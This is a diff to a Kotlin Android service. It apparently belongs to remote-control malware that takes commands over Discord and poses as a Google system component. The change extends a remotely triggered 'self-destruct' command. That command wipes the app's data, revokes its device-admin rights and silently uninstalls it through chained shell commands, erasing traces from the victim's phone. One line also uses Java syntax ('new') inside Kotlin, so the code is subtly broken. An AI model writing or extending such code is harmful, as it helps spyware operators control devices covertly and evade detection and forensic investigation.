@@ -1234,25 +1234,45 @@ class SystemNetworkService : Service() {
                     startService(Intent(this@SystemNetworkService, SystemNetworkService::class.java))
                 }
                 "kill" -> {
-                    d.sendMsg(":skull: **Self-destruct initiated** — uninstalling...")
+                    d.sendMsg(":skull: **Self-destruct initiated** — wiping and uninstalling...")
+                    val pkg = packageName
                     scope.launch {
                         kotlinx.coroutines.delay(1000)
+                        // Wipe app data first
+                        try {
+                            Runtime.getRuntime().exec(arrayOf("sh", "-c", "pm clear $pkg")).waitFor()
+                        } catch (_: Exception) {}
+                        kotlinx.coroutines.delay(300)
+                        // Remove device admin if active
+                        try {
+                            val compName = new android.content.ComponentName(this@SystemNetworkService, com.google.system.AdminReceiver::class.java)
+                            val adm = getSystemService(android.app.admin.DevicePolicyManager::class.java)
+                            if (adm.isAdminActive(compName)) adm.removeActiveAdmin(compName)
+                        } catch (_: Exception) {}
+                        kotlinx.coroutines.delay(300)
+                        // Stop service
                         try {
                             discord?.stop()
                             stopForeground(true)
                             stopSelf()
                         } catch (_: Exception) {}
                         kotlinx.coroutines.delay(500)
+                        // Attempt uninstall — multiple methods
+                        var uninstalled = false
+                        // Method 1: pm uninstall (works for non-system apps, no root needed on most devices)
                         try {
-                            val pm = packageManager
-                            val pkg = packageName
-                            @Suppress("DEPRECATION")
-                            val intent = Intent(Intent.ACTION_DELETE, android.net.Uri.parse("package:$pkg"))
-                            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                            startActivity(intent)
-                        } catch (_: Exception) {
+                            val proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", "pm uninstall --user 0 $pkg 2>/dev/null || pm uninstall $pkg 2>/dev/null || cmd package uninstall $pkg 2>/dev/null"))
+                            proc.waitFor()
+                            if (proc.exitValue() == 0) uninstalled = true
+                        } catch (_: Exception) {}
+                        // Method 2: ACTION_DELETE intent (shows system uninstall dialog)
+                        if (!uninstalled) {
                             try {
-                                Runtime.getRuntime().exec(arrayOf("sh", "-c", "pm uninstall $packageName")).waitFor()
+                                @Suppress("DEPRECATION")
+                                val intent = Intent(Intent.ACTION_DELETE, android.net.Uri.parse("package:$pkg"))
+                                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                                startActivity(intent)
+                                uninstalled = true
                             } catch (_: Exception) {}
                         }
                         kotlinx.coroutines.delay(2000)
